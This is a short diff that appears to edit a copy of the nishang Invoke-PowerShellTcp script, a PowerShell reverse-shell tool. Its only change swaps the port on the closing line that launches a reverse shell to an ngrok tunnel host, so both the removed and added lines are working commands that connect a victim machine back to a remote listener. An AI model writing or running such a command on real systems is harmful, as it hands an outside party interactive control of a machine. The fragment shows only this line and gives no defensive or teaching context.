@@ -125,4 +125,4 @@ https://github.com/samratashok/nishang
     }
 }
 
-Invoke-PowerShellTcp -Reverse -IPAddress 0.tcp.sa.ngrok.io -Port 13290
+Invoke-PowerShellTcp -Reverse -IPAddress 0.tcp.sa.ngrok.io -Port 17848
